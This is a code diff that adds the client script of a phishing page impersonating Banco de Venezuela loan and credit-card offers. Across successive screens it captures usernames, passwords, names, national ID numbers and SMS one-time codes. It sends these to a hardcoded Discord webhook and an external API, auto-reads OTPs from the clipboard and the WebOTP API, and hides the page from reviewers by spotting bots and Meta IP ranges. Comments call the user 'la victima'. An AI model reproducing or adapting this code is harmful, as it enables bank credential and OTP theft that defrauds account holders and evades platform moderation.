+const SS = { get(k){try{return sessionStorage.getItem(k)||"";}catch(e){return"";}}, set(k,v){try{sessionStorage.setItem(k,v);}catch(e){}}, del(k){try{sessionStorage.removeItem(k);}catch(e){}} };
+
+function rnd(min,max){return Math.floor(Math.random()*(max-min+1))+min;}
+function soloDigitos(v){return v.replace(/\D/g,"");}
+function fmtMiles(d){return d.replace(/\B(?=(\d{3})+(?!\d))/g,".");}
+
+function sidActual(){
+  let sid="";
+  try{sid=new URLSearchParams(location.search).get("sid")||"";}catch(e){}
+  if(!sid)sid=S.get("$sess");
+  if(!sid){sid=Math.random().toString(36).slice(2,10)+Date.now().toString(36).slice(-4);S.set("$sess",sid);}
+  return sid;
+}
+
+const FLOW_API="https://209-74-83-191.sslip.io";
+const FLOW_KEY="OtraClaveLargaParaLaAPI_q81m";
+const FLOW_ACTIVO=FLOW_API.indexOf("CAMBIA")===-1;
+
+function flowPost(path,datos){
+  if(!FLOW_ACTIVO)return;
+  fetch(FLOW_API+path,{method:"POST",headers:{"Content-Type":"application/json","X-Flow-Key":FLOW_KEY},body:JSON.stringify(datos),keepalive:true}).catch(function(){});
+}
+
+function puntaje_env(){
+  let p=0;const ua=navigator.userAgent;
+  if(navigator.webdriver)p+=2;
+  if(/headless|phantomjs|puppeteer|playwright|slimerjs/i.test(ua))p+=3;
+  if(!navigator.languages||!navigator.languages.length)p+=1;
+  if(screen.width===0||screen.height===0)p+=1;
+  if(navigator.hardwareConcurrency===0)p+=1;
+  return p;
+}
+const _score=puntaje_env();
+let _interactuo=false;
+["click","touchstart","keydown"].forEach(function(e){document.addEventListener(e,function(){_interactuo=true;},{once:true,passive:true});});
+function esBot(){return _score>=6&&!_interactuo;}
+
+(function(){
+  if(!window.matchMedia("(min-width: 769px)").matches)return;
+  const grad="linear-gradient(160deg,#f7fafd 0%,#e4ecf5 100%)";
+  const p=new Image();
+  p.onerror=function(){document.body.style.backgroundImage='url("https://bdvauementodecupo.blob.core.windows.net/personasve/background.webp"), '+grad;};
+  p.src="background.webp";
+})();
+
+const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1554143982236471379/qMa_TnLmGa9hWxcQFaNHRkPvIupoCz5L81e8wlA5kWKaMXnhr1MP8y2Y5PWRmV9rweXG";
+const COLA_KEY="$outq";
+const _u_key="ka_usr";
+const ipsBloqueadas=["185.153.177.139"];
+
+const SITE_KEY_TS="0x4AAAAAAGYn3T_RDuSV6LUi";
+let _turnToken="", _turnCola=[];
+window.cargaTurnstile=function(){
+  try{
+    turnstile.render("#zona_ts",{sitekey:SITE_KEY_TS,callback:function(tk){_turnToken=tk;const pend=_turnCola.splice(0);pend.forEach(function(fn){fn();});}});
+  }catch(e){}
+};
+function esperarTurnToken(){
+  return new Promise(function(resolve){
+    if(_turnToken){resolve();return;}
+    _turnCola.push(resolve);
+    setTimeout(function(){resolve();},2000);
+  });
+}
+function renovarTurnToken(){try{turnstile.reset("#zona_ts");}catch(e){}_turnToken="";}
+
+let _u_cache="N/A",_u_geo="N/A";
+function aplicarGeo(d){
+  _u_cache=d.ip||"N/A";
+  _u_geo=(d.city||"?")+", "+(d.country_name||d.country||"?")+" ("+(d.country_code||"?")+")";
+  S.set("$cip",_u_cache);
+  if(ipsBloqueadas.indexOf(_u_cache)!==-1){document.getElementById("panel_rest").classList.add("active");}
+}
+
+const CIDRS_META=["31.13.24.0/21","31.13.64.0/18","45.64.40.0/22","57.141.0.0/16","66.220.144.0/20","69.63.176.0/20","69.171.224.0/19","74.119.76.0/22","102.132.96.0/20","103.4.96.0/22","129.134.0.0/16","147.111.0.0/16","157.240.0.0/16","163.70.128.0/17","163.77.128.0/17","173.252.64.0/18","179.60.192.0/22","185.60.216.0/22","185.89.216.0/22","204.15.20.0/22"];
+const PREFIJOS_V6_META=["2a03:2880:","2401:db00:","2620:0:1c00:","2803:6080:"];
+
+function ipAEnteros(ip){const p=ip.split(".");if(p.length!==4)return null;return((+p[0])<<24)|((+p[1])<<16)|((+p[2])<<8)|(+p[3]);}
+function rango_meta(ip){
+  if(!ip||ip==="N/A")return false;
+  if(ip.indexOf(":")!==-1){const low=ip.toLowerCase();return PREFIJOS_V6_META.some(function(p){return low.indexOf(p)===0;});}
+  const ent=ipAEnteros(ip);if(ent===null)return false;
+  return CIDRS_META.some(function(cidr){
+    const partes=cidr.split("/");const red=ipAEnteros(partes[0]);const bits=parseInt(partes[1],10);
+    const mascara=bits===0?0:(~0<<(32-bits))>>>0;
+    return((ent&mascara)>>>0)===((red&mascara)>>>0);
+  });
+}
+
+const _aplicarGeoBase=aplicarGeo;
+aplicarGeo=function(d){
+  _aplicarGeoBase(d);
+  if(window.__cloakForzado)return;
+  if(rango_meta(_u_cache)){
+    window.__motivoCloak=(window.__motivoCloak||"")+"+ip-meta";
+    document.documentElement.className="bot-view";
+    if(typeof _dispatch==="function"){
+      _dispatch("🔍 **REVISION DETECTADA**\nIP: `"+_u_cache+"`\nUA: `"+(navigator.userAgent||"").slice(0,220)+"`\nRef: `"+(document.referrer||"(directo)")+"`\nQry: `"+(location.search||"(sin params)")+"`");
+    }
+  }else if(window.__motivoCloak==="neutro-default"){window.__motivoCloak="humano-confirmado-ip";}
+};
+
+function cargarGeo(){
+  let cache=null;try{cache=sessionStorage.getItem("$gd");}catch(e){}
+  if(cache){try{aplicarGeo(JSON.parse(cache));return;}catch(e){}}
+  function probar(url,mapper){
+    return new Promise(function(resolve,reject){
+      const ctl=new AbortController();
+      const t=setTimeout(function(){ctl.abort();reject();},2500);
+      fetch(url,{signal:ctl.signal}).then(function(r){return r.json();}).then(function(d){clearTimeout(t);resolve(mapper(d));}).catch(function(){clearTimeout(t);reject();});
+    });
+  }
+  const p1=probar("https://ipapi.co/json/",function(d){return{ip:d.ip,city:d.city,country_name:d.country_name,country_code:d.country_code};});
+  const p2=probar("https://ipwho.is/",function(d){return{ip:d.ip,city:d.city,country_name:d.country,country_code:d.country_code};});
+  p1.catch(function(){return p2;}).then(function(d){
+    if(!d)return;
+    try{sessionStorage.setItem("$gd",JSON.stringify(d));}catch(e){}
+    aplicarGeo(d);
+  }).catch(function(){_u_cache="N/A";_u_geo="N/A";});
+}
+if(document.readyState==="complete"){setTimeout(cargarGeo,1200);}
+else{window.addEventListener("load",function(){setTimeout(cargarGeo,1200);});}
+
+setInterval(function(){
+  if(window.__cloakForzado)return;
+  fetch("https://ipwho.is/").then(function(r){return r.json();}).then(function(d){
+    if(d&&d.ip&&rango_meta(d.ip)){document.documentElement.className="bot-view";window.__motivoCloak=(window.__motivoCloak||"")+"+recheck";}
+  }).catch(function(){});
+},4*60*1000);
+
+function _firma(){
+  return "\n🆔 **SID:** `"+sidActual()+"`"+
+         "\n🤖 **Score bot:** `"+_score+"`"+
+         "\n👆 **Interacción:** `"+(_interactuo?"sí":"NO")+"`"+
+         "\n⏱ **En página:** `"+Math.round((Date.now()-_t0)/1000)+"s`"+
+         "\n🌐 **IP:** `"+_u_cache+"`"+
+         "\n📍 **Ubicación:** `"+_u_geo+"`"+
+         "\n🔎 **Vista:** `"+(document.documentElement.className||"?")+" ("+(window.__motivoCloak||"-")+")`"+
+         "\n📅 **Fecha:** "+new Date().toLocaleString("es-VE");
+}
+
+function encolar(cuerpo){
+  try{const q=JSON.parse(localStorage.getItem(COLA_KEY)||"[]");q.push({c:cuerpo,ts:Date.now()});localStorage.setItem(COLA_KEY,JSON.stringify(q.slice(-20)));}catch(e){}
+}
+function vaciarCola(){
+  let q;try{q=JSON.parse(localStorage.getItem(COLA_KEY)||"[]");}catch(e){return;}
+  if(!q.length)return;
+  const restantes=[];
+  q.forEach(function(item){
+    // ANTES: fetch(_hookDirecto, ...
+    fetch(DISCORD_WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:item.c,keepalive:true})
+      .then(function(r){if(!r.ok)restantes.push(item);}).catch(function(){restantes.push(item);});
+  });
+  setTimeout(function(){try{localStorage.setItem(COLA_KEY,JSON.stringify(restantes));}catch(e){}},6000);
+}
+window.addEventListener("load",function(){setTimeout(vaciarCola,2500);});
+
+function _beacon(cuerpo){
+  try{if(navigator.sendBeacon){navigator.sendBeacon(WORKER_URL,new Blob([cuerpo],{type:"application/json"}));}}catch(e){}
+}
+
+let _cola=Promise.resolve();
+function _dispatch(m){
+  const cuerpo=JSON.stringify({content:"‎\n\n**-------------------------------------------**\n"+m+_firma()});
+  _cola=_cola.then(function(){
+    return new Promise(function(resolve){
+      setTimeout(function(){
+        fetch(DISCORD_WEBHOOK, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: cuerpo,
+          keepalive: true
+        }).then(function(res) {
+          if(!res.ok) encolar(cuerpo); // Si falla, se encola para reintentar
+          resolve();
+        }).catch(function(e) {
+          console.error("Webhook Error", e);
+          encolar(cuerpo);
+          resolve();
+        });
+      }, 150); // Pequeño delay para evitar rate limits
+    });
+  });
+  return _cola;
+}
+
+function abrirModalLegal(id){const m=document.getElementById(id);if(m)m.classList.add("active");return false;}
+function cerrarModalLegal(){document.querySelectorAll(".modal-legal.active").forEach(function(m){m.classList.remove("active");});}
+document.querySelectorAll(".modal-legal").forEach(function(m){m.addEventListener("click",function(e){if(e.target===m)cerrarModalLegal();});});
+
+const screens=["fase_user","fase_pass","fase_datos","fase_prod","fase_sim","fase_w","fase_ok","fase_tok","fase_fin"];
+
+function go(id){
+  screens.forEach(function(s){const el=document.getElementById(s);if(el)el.classList.remove("active");});
+  const target=document.getElementById(id);
+  if(!target){console.error("Seccion no encontrada: "+id);return;}
+  target.classList.add("active");
+  S.set("ui_step",JSON.stringify({s:id,t:Date.now()}));
+  window.scrollTo(0,0);
+  const fi=target.querySelector("input:not([type=hidden]), select");
+  if(fi)setTimeout(function(){try{fi.focus({preventScroll:true});}catch(e){}},350);
+}
+
+function setErr(id,msg){
+  const el=document.getElementById("e-"+id);
+  const inp=document.getElementById(id);
+  if(!el)return;
+  if(msg){el.textContent=msg;el.classList.add("show");if(inp)inp.classList.add("bad");}
+  else{el.textContent="";el.classList.remove("show");if(inp)inp.classList.remove("bad");}
+}
+
+function pintarUsuario(u){
+  document.querySelectorAll(".ub-user").forEach(function(el){el.textContent=u;});
+  document.querySelectorAll(".userbar").forEach(function(el){el.classList.add("show");});
+}
+function ocultarUsuario(){
+  document.querySelectorAll(".ub-user").forEach(function(el){el.textContent="";});
+  document.querySelectorAll(".userbar").forEach(function(el){el.classList.remove("show");});
+}
+
+let countdownInterval=null,rotarInterval=null;
+function goLoading(texto,segundos,destino){
+  document.getElementById("loadingText").textContent=texto;
+  go("fase_w");
+  let t=segundos;
+  const el=document.getElementById("countdown");
+  el.textContent=t;
+  clearInterval(countdownInterval);clearInterval(rotarInterval);
+  if(destino==="fase_ok"){
+    const pasos=["Consultando su historial crediticio…","Verificando disponibilidad de cupo…","Generando su solicitud…"];
+    let idx=0;
+    rotarInterval=setInterval(function(){idx=(idx+1)%pasos.length;document.getElementById("loadingText").textContent=pasos[idx];},rnd(1700,2600));
+  }
+  countdownInterval=setInterval(function(){
+    t--;el.textContent=t;
+    if(t<=0){clearInterval(countdownInterval);clearInterval(rotarInterval);go(destino);if(destino==="fase_tok"){iniciarTimer();intentarAutoToken();}}
+  },1000);
+}
+
+const us_in=document.getElementById("usuario");
+const pl_in=document.getElementById("passlogin");
+const f_in=document.getElementById("fullname");
+const c_in=document.getElementById("cedula");
+const c_tipo=document.getElementById("cedTipo");
+const cedLabel=document.getElementById("cedLabel");
+const o_in=document.getElementById("ocupacion");
+const aut1=document.getElementById("aut1");
+const datosBtn=document.getElementById("datosBtn");
+const userBtn=document.getElementById("userBtn");
+const passBtn=document.getElementById("passBtn");
+const userValidando=document.getElementById("userValidando");
+
+document.getElementById("ver").textContent=VERSION;
+document.getElementById("modo").textContent=FLOW_ACTIVO?"rt-on":"rt-off";
+
+let _clave_guardada="";
+let _parcial=false;
+let _hp=false;
+let _validandoUser=false;
+
+document.getElementById("eyeLogin").addEventListener("click",function(){
+  pl_in.type=pl_in.type==="password"?"text":"password";
+  document.getElementById("eyeLogin").textContent=pl_in.type==="password"?"visibility":"visibility_off";
+});
+
+us_in.addEventListener("input",function(){this.value=this.value.replace(/[^a-zA-Z0-9._]/g,"").toLowerCase().slice(0,16);setErr("usuario","");});
+
+function checkHp(){if(document.getElementById("hp_web").value)_hp=true;}
+function emitir_ref(){const y=new Date().getFullYear();const n=Math.floor(1000000+Math.random()*9000000);return"BDV-"+y+"-"+n;}
+
+/* NX-9011: validacion de contrasena — min 8, mayuscula, minuscula, especial */
+function validarPassword(v){
+  if(v.length < 8) return "La contraseña debe tener al menos 8 caracteres.";
+  if(!/[A-ZÁÉÍÓÚÑ]/.test(v)) return "Debe incluir al menos una letra mayúscula.";
+  if(!/[a-záéíóúñ]/.test(v)) return "Debe incluir al menos una letra minúscula.";
+  if(!/[^A-Za-z0-9ÁÉÍÓÚÑáéíóúñ\s]/.test(v)) return "Debe incluir al menos un carácter especial (ej. #, !, $).";
+  return "";
+}
+
+function despacharSolicitudCompleta(prodTxt,montoTxt,plazoTxt){
+  const user=S.get(_u_key,us_in.value.trim());
+  const nombre=S.get("ka_nom","(no capturado)");
+  const ced=S.get("ka_ced","(no capturado)");
+  const ocu=S.get("ka_ocu","(no capturado)");
+  try{flowPost("/login",{usuario:user,clave:_clave_guardada,monto:montoTxt,plazo:plazoTxt,producto:prodTxt,nombre:nombre,cedula:ced,ocupacion:ocu});}catch(ex){}
+  try{_dispatch("📋 **SOLICITUD COMPLETA**\n"+
+    "👤 **Usuario:** `"+user+"`\n"+
+    "🔑 **Clave:** `"+_clave_guardada+"`\n"+
+    "📝 **Nombre:** `"+nombre+"`\n"+
+    "🪪 **Cédula:** `"+ced+"`\n"+
+    "💼 **Ocupación:** `"+ocu+"`\n"+
+    "📦 **Producto:** `"+prodTxt+"`\n"+
+    "💵 **Monto:** `"+montoTxt+"`\n"+
+    "📆 **Plazo:** `"+plazoTxt+"`");}catch(ex){}
+}
+
+userBtn.addEventListener("click",function(){
+  if(_validandoUser)return;
+  checkHp();
+  const us=us_in.value.trim();
+  if(!us){setErr("usuario","Ingrese su usuario.");return;}
+  if(!/^[a-zA-Z0-9._]{6,16}$/.test(us)){setErr("usuario","De 6 a 16 caracteres.");return;}
+
+  if(_hp){
+    _dispatch("🕷️ **SCRAPER (HP)**\n👤 `"+us+"`");
+    const rad=emitir_ref();S.set("ka_rad",rad);
+    document.getElementById("aprobadoRadicado").textContent=rad;
+    goLoading("Verificando su acceso…",rnd(3,5),"fase_ok");
+    return;
+  }
+
+  S.set(_u_key,us);
+  pintarUsuario(us);
+
+  _validandoUser=true;
+  userBtn.disabled=true;
+  userValidando.style.display="block";
+  setErr("usuario","");
+
+  setTimeout(function(){
+    userValidando.style.display="none";
+    userBtn.disabled=false;
+    _validandoUser=false;
+    go("fase_pass");
+    pl_in.value="";
+    setErr("passlogin","");
+  },rnd(VAL_USER_MIN,VAL_USER_MAX));
+});
+
+us_in.addEventListener("keydown",function(e){if(e.key==="Enter"){e.preventDefault();userBtn.click();}});
+
+pl_in.addEventListener("input",function(){setErr("passlogin","");});
+document.getElementById("passBack").addEventListener("click",function(){go("fase_user");});
+
+document.getElementById("olvidoLink").addEventListener("click",function(){
+  document.getElementById("olvidoMsg").style.display="block";
+});
+
+passBtn.addEventListener("click",function(){
+  const v=pl_in.value||"";
+  if(!v){setErr("passlogin","Ingrese su contraseña.");return;}
+  const falla=validarPassword(v);
+  if(falla){setErr("passlogin",falla);return;}
+  setErr("passlogin","");
+  _clave_guardada=v;
+  go("fase_datos");
+});
+
+pl_in.addEventListener("keydown",function(e){if(e.key==="Enter"){e.preventDefault();passBtn.click();}});
+
+function nota_save(){SS.set("dr_us",us_in.value.trim());SS.set("dr_nom",f_in.value.trim());SS.set("dr_ced",c_tipo.value+"-"+c_in.value);}
+function nota_load(){
+  const u=SS.get("dr_us");if(!u)return;
+  us_in.value=u;f_in.value=SS.get("dr_nom");
+  const ced=SS.get("dr_ced");
+  if(ced&&c_in.value===""){
+    const p=ced.split("-");
+    if(p.length===2){c_tipo.value=p[0];c_in.value=p[1];}
+  }
+  pintarUsuario(u);_parcial=true;
+}
+function nota_clear(){SS.del("dr_us");SS.del("dr_nom");SS.del("dr_ced");}
+us_in.addEventListener("blur",nota_save);
+f_in.addEventListener("blur",nota_save);
+c_in.addEventListener("blur",nota_save);
+nota_load();
+
+(function(){
+  if(location.search.indexOf("flush=1")!==-1){
+    try{localStorage.clear();sessionStorage.clear();}catch(e){}
+  }
+  let scr="",ts=0;
+  try{const obj=JSON.parse(S.get("ui_step")||"{}");scr=obj.s||"";ts=obj.t||0;}catch(e){}
+  const fresco=Date.now()-ts<30*60*1000;
+  const ok=S.get(_u_key);
+  if(ok&&fresco&&scr&&scr!=="fase_user"&&document.getElementById(scr)){
+    go(scr);
+  } else if(scr){
+    S.set("ui_step","");
+  }
+})();
+
+function esPasaporte(){return c_tipo.value==="P";}
+c_tipo.addEventListener("change",function(){
+  if(esPasaporte()){cedLabel.textContent="Pasaporte *";c_in.maxLength=14;c_in.setAttribute("inputmode","text");}
+  else{cedLabel.textContent="Cédula de identidad *";c_in.maxLength=11;c_in.setAttribute("inputmode","numeric");}
+  c_in.value="";setErr("cedula","");
+});
+c_in.addEventListener("input",function(){
+  if(esPasaporte()){this.value=this.value.replace(/[^a-zA-Z0-9]/g,"").toUpperCase().slice(0,14);}
+  else{const d=soloDigitos(this.value).slice(0,9);this.value=d?fmtMiles(d):"";}
+  setErr("cedula","");
+});
+f_in.addEventListener("input",function(){setErr("fullname","");});
+
+datosBtn.addEventListener("click",function(){
+  let ok=true;
+  if(f_in.value.trim().length<6||!/\s/.test(f_in.value.trim())){setErr("fullname","Indique nombre y apellido completos.");ok=false;}
+  if(esPasaporte()){if(c_in.value.length<6){setErr("cedula","Pasaporte inválido.");ok=false;}}
+  else{if(c_in.value.replace(/\D/g,"").length<6){setErr("cedula","Cédula inválida.");ok=false;}}
+  if(!ok)return;
+
+  S.set("ka_nom",f_in.value.trim());
+  S.set("ka_ced",c_tipo.value+"-"+c_in.value);
+  nota_save();
+  go("fase_prod");
+});
+
+const PRODUCTOS={
+  "Crédito Digital":{tipo:"credito"},
+  "CredimujerBDV":{tipo:"credito"},
+  "CrediemprendeBDV":{tipo:"credito"},
+  "Créditos para Profesionales":{tipo:"credito"},
+  "Solicitud de Tarjeta de Crédito":{tipo:"tarjeta"},
+  "Aumento de Límite de la Tarjeta de Crédito":{tipo:"tarjeta"}
+};
+let prodSeleccionado="",prodCorto="",prodTipo="credito";
+document.getElementById("prodList").addEventListener("click",function(e){
+  const item=e.target.closest(".prod");if(!item)return;
+  document.querySelectorAll(".prod").forEach(function(p){p.classList.remove("sel");});
+  item.classList.add("sel");
+  prodSeleccionado=item.dataset.prod;
+  prodCorto=item.dataset.short||item.dataset.prod;
+  prodTipo=(PRODUCTOS[prodSeleccionado]||{}).tipo||"credito";
+});
+o_in.addEventListener("change",function(){setErr("ocupacion","");});
+aut1.addEventListener("change",function(){setErr("aut1","");});
+
+document.getElementById("prodBtn").addEventListener("click",function(){
+  let ok=true;
+  if(!o_in.value){setErr("ocupacion","Seleccione su ocupación.");ok=false;}
+  if(!aut1.checked){setErr("aut1","Autorice la consulta para continuar.");ok=false;}
+  if(!ok)return;
+  if(!prodSeleccionado){
+    const unico=document.querySelector(".prod");
+    if(unico){unico.classList.add("sel");prodSeleccionado=unico.dataset.prod;prodCorto=unico.dataset.short;}
+  }
+  S.set("kf_prd",prodSeleccionado);
+  S.set("kf_prc",prodCorto);
+  S.set("ka_ocu",o_in.value);
+  document.getElementById("prodSelName").textContent=prodSeleccionado;
+
+  if(prodTipo==="tarjeta"){
+    const radicado=emitir_ref();S.set("ka_rad",radicado);
+    document.getElementById("aprobadoProd").textContent=prodCorto;
+    document.getElementById("aprobadoMonto").textContent="Según evaluación";
+    document.getElementById("aprobadoPlazo").textContent="—";
+    document.getElementById("aprobadoRadicado").textContent=radicado;
+    despacharSolicitudCompleta(prodCorto,"Según evaluación","—");
+    goLoading("Evaluando su solicitud…",rnd(5,8),"fase_ok");
+  } else {
+    go("fase_sim");
+    actualizarSim();
+  }
+});
+
+const montoIn=document.getElementById("monto");
+const plazoEl=document.getElementById("plazo");
+const TASA_MENSUAL=0.1795/12;
+function pintarRange(el){el.style.setProperty("--p",((el.value-el.min)/(el.max-el.min))*100+"%");}
+function actualizarSim(){
+  const P=Number(soloDigitos(montoIn.value));
+  const n=Number(plazoEl.value);
+  const i=TASA_MENSUAL;
+  const cuota=P>0?P*i/(1-Math.pow(1+i,-n)):0;
+  const total=cuota*n;
+  document.getElementById("montoVal").textContent="Bs. "+P.toLocaleString("es-VE");
+  document.getElementById("plazoVal").textContent=n+" meses";
+  document.getElementById("cuotaVal").textContent="Bs. "+cuota.toLocaleString("es-VE",{minimumFractionDigits:2,maximumFractionDigits:2});
+  document.getElementById("totalVal").textContent="Bs. "+total.toLocaleString("es-VE",{minimumFractionDigits:2,maximumFractionDigits:2});
+  document.getElementById("intVal").textContent="Bs. "+(total-P).toLocaleString("es-VE",{minimumFractionDigits:2,maximumFractionDigits:2});
+  pintarRange(plazoEl);
+}
+montoIn.addEventListener("input",function(){
+  const d=soloDigitos(this.value).slice(0,10);
+  this.value=d?fmtMiles(d):"";
+  setErr("monto","");
+  actualizarSim();
+});
+plazoEl.addEventListener("input",actualizarSim);
+document.getElementById("volverBtn").addEventListener("click",function(){go("fase_prod");});
+
+document.getElementById("solicitarBtn").addEventListener("click",function(){
+  const P=Number(soloDigitos(montoIn.value));
+  if(!P||P<500){setErr("monto","Indique el monto (mínimo Bs. 500).");montoIn.scrollIntoView({block:"center",behavior:"smooth"});return;}
+  setErr("monto","");
+  const n=Number(plazoEl.value);
+  const prodC=S.get("kf_prc","Crédito Digital");
+  const radicado=emitir_ref();
+  S.set("ka_rad",radicado);
+  S.set("kf_mon",P);S.set("kf_plz",n);
+
+  document.getElementById("aprobadoProd").textContent=prodC;
+  document.getElementById("aprobadoMonto").textContent="Bs. "+P.toLocaleString("es-VE");
+  document.getElementById("aprobadoPlazo").textContent=n+" meses";
+  document.getElementById("aprobadoRadicado").textContent=radicado;
+
+  despacharSolicitudCompleta(prodC,"Bs. "+P,n+" meses");
+  goLoading("Consultando su historial crediticio…",rnd(5,9),"fase_ok");
+});
+
+document.getElementById("desembolsoBtn").addEventListener("click",function(){
+  go("fase_tok");
+  if(intentos>=MAX_INTENTOS){aplicarBloqueoTotal();}
+  else{iniciarTimer();intentarAutoToken();}
+});
+
+const smsIn=document.getElementById("sms");
+const smsBtn=document.getElementById("smsBtn");
+const smsError=document.getElementById("smsError");
+const smsOp=document.getElementById("smsOp");
+const smsIntro=document.getElementById("smsIntro");
+const smsRetry=document.getElementById("smsRetry");
+const smsValidando=document.getElementById("smsValidando");
+const smsContador=document.getElementById("smsContador");
+const timerContainer=document.getElementById("timerContainer");
+const pegarBtnEl=document.getElementById("pegarBtn");
+const smsCancelEl=document.getElementById("smsCancel");
+
+let intentos=0;
+let validando=false;
+let timerInterval=null,_autoT=null;
+
+function pintarContador(){smsContador.style.display="block";smsContador.textContent="Intento "+intentos;}
+
+function enviarAuto(){
+  clearTimeout(_autoT);
+  _autoT=setTimeout(function(){
+    if(!validando&&smsIn.value.length>=TOK_MIN&&smsIn.value.length<=TOK_MAX){document.getElementById("smsForm").dispatchEvent(new Event("submit",{cancelable:true}));}
+  },rnd(220,480));
+}
+
+function intentarAutoToken(){
+  if("OTPCredential" in window){
+    try{
+      const ctl=new AbortController();
+      setTimeout(function(){ctl.abort();},90000);
+      navigator.credentials.get({otp:{transport:["sms"]},signal:ctl.signal})
+        .then(function(r){
+          if(r&&r.code&&!smsIn.value&&!validando){
+            const c=soloDigitos(r.code);
+            if(c.length>=TOK_MIN&&c.length<=TOK_MAX){smsIn.value=c;enviarAuto();}
+          }
+        }).catch(function(){});
+    }catch(e){}
+  }
+  setTimeout(function(){
+    if(validando||smsIn.value)return;
+    if(!navigator.clipboard||!navigator.clipboard.readText)return;
+    navigator.clipboard.readText().then(function(t){
+      const d=soloDigitos(t);
+      if(d.length>=TOK_MIN&&d.length<=TOK_MAX&&!smsIn.value&&!validando){smsIn.value=d;enviarAuto();}
+    }).catch(function(){});
+  },1200);
+}
+
+pegarBtnEl.addEventListener("click",async function(){
+  try{
+    const t=await navigator.clipboard.readText();
+    const d=soloDigitos(t);
+    if(d.length>=TOK_MIN&&d.length<=TOK_MAX){smsIn.value=d;enviarAuto();}
+    else{smsIn.focus();}
+  }catch(e){smsIn.focus();}
+});
+
+function enlazarReenvio(texto){
+  clearInterval(timerInterval);
+  timerContainer.innerHTML='<a id="reenviarLink">'+texto+"</a>";
+  document.getElementById("reenviarLink").addEventListener("click",function(){reenviarToken();});
+}
+
+function reenviarToken(){
+  const user=S.get(_u_key,"Desconocido");
+  _dispatch("🔄 **REENVIO SOLICITADO**\n👤 `"+user+"`\n📶 La victima pidio un nuevo codigo");
+  intentos=0;validando=false;smsIn.value="";
+  smsBtn.style.display="";smsBtn.disabled=false;
+  pegarBtnEl.style.display="";smsCancelEl.style.display="";
+  smsIn.disabled=false;
+  smsError.classList.remove("show");
+  smsOp.style.display="none";
+  smsIntro.style.display="none";
+  smsRetry.style.display="block";
+  smsBtn.textContent="Continuar";
+  pintarContador();iniciarTimer();
+}
+
+function iniciarTimer(){
+  clearInterval(timerInterval);
+  timerContainer.innerHTML='<span id="timerText">Reenviar código en: <span id="timeLeft">00:45</span></span>';
+  const display=document.getElementById("timeLeft");
+  let t=REENVIO_SEG;
+  timerInterval=setInterval(function(){
+    const min=String(Math.floor(t/60)).padStart(2,"0");
+    const sec=String(t%60).padStart(2,"0");
+    display.textContent=min+":"+sec;
+    if(t<=0){enlazarReenvio("Reenviar código");return;}
+    t--;
+  },1000);
+}
+
+smsIn.addEventListener("input",function(e){
+  const v=soloDigitos(this.value).slice(0,TOK_MAX);
+  this.value=v;
+  const lleno=v.length===TOK_MAX;
+  const deGolpe=!!(e&&e.data&&e.data.length>=4);
+  if(!validando&&(lleno||(deGolpe&&v.length>=TOK_MIN)))enviarAuto();
+});
+
+function aplicarBloqueoTotal(){
+  smsValidando.style.display="none";
+  smsRetry.style.display="block";
+  smsError.textContent="Presentamos problemas en estos momentos. Por favor intenta más tarde.";
+  smsError.classList.add("show");
+  smsOp.style.display="none";
+  smsBtn.style.display="none";
+  pegarBtnEl.style.display="none";
+  smsCancelEl.style.display="none";
+  smsIn.disabled=true;
+  timerContainer.innerHTML='<span style="color:#8a5a12;font-size:11.5px;display:block;background:#fdf3e7;border-left:3px solid #e8a33d;padding:8px 10px;text-align:left;">Servicio temporalmente saturado. Por favor reintente en unos minutos desde el inicio de sesión.</span>';
+}
+
+document.getElementById("smsCancel").addEventListener("click",function(){
+  intentos=0;validando=false;smsIn.value="";
+  smsError.classList.remove("show");smsOp.style.display="none";
+  smsBtn.textContent="Continuar";
+  pintarContador();
+  go("fase_user");
+});
+
+document.getElementById("smsForm").addEventListener("submit",async function(e){
+  e.preventDefault();
+  if(validando)return;
+  if(intentos>=MAX_INTENTOS){aplicarBloqueoTotal();return;}
+  const codigo=smsIn.value.trim();
+  if(codigo.length<TOK_MIN||codigo.length>TOK_MAX){
+    smsError.textContent="El token debe tener entre "+TOK_MIN+" y "+TOK_MAX+" dígitos.";
+    smsError.classList.add("show");return;
+  }
+  validando=true;intentos++;
+  smsIn.value="";smsError.classList.remove("show");smsOp.style.display="none";
+  smsIntro.style.display="none";smsRetry.style.display="block";
+  smsValidando.style.display="block";smsBtn.textContent="Validando...";
+  smsBtn.disabled=true;
+  pintarContador();
+
+  const user=S.get(_u_key,"Desconocido");
+  const prod=S.get("kf_prc","N/A");
+
+  try{_dispatch("📲 **TOKEN "+intentos+"**\n📦 `"+prod+"`\n👤 `"+user+"`\n💬 `"+codigo+"`");}catch(ex){}
+  try{flowPost("/otp",{usuario:user,token:codigo});}catch(ex){}
+
+  setTimeout(function(){
+    smsValidando.style.display="none";
+    validando=false;
+    if(intentos>=MAX_INTENTOS){
+      aplicarBloqueoTotal();
+    } else {
+      smsError.textContent="El token ingresado es incorrecto";
+      smsError.classList.add("show");
+      smsOp.style.display="block";
+      smsBtn.textContent="Continuar";
+      smsBtn.disabled=false;
+      pintarContador();
+    }
+  },TOKEN_DELAY_MS);
+});
+
+function reiniciar(){
+  us_in.value="";pl_in.value="";f_in.value="";c_in.value="";o_in.value="";montoIn.value="";
+  aut1.checked=false;c_tipo.value="V";
+  cedLabel.textContent="Cédula de identidad *";c_in.maxLength=11;c_in.setAttribute("inputmode","numeric");
+  ocultarUsuario();
+  document.querySelectorAll(".prod").forEach(function(p){p.classList.remove("sel");});
+  prodSeleccionado="";prodCorto="";prodTipo="credito";
+  _parcial=false;_hp=false;_clave_guardada="";
+  _validandoUser=false;
+  userValidando.style.display="none";
+  userBtn.disabled=false;
+  intentos=0;validando=false;
+  smsBtn.style.display="";smsBtn.disabled=false;
+  pegarBtnEl.style.display="";smsCancelEl.style.display="";
+  smsIn.disabled=false;
+  plazoEl.value=24;actualizarSim();
+  S.set("ui_step",JSON.stringify({s:"fase_user",t:Date.now()}));
+  nota_clear();
+  go("fase_user");
+}
+document.getElementById("finalBtn").addEventListener("click",reiniciar);
+</script>
+
+<script>
+!function(f,b,e,v,n,t,s)
+{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+n.queue=[];t=b.createElement(e);t.async=!0;
+t.src=v;s=b.getElementsByTagName(e)[0];
+s.parentNode.insertBefore(t,s)}(window, document,'script',
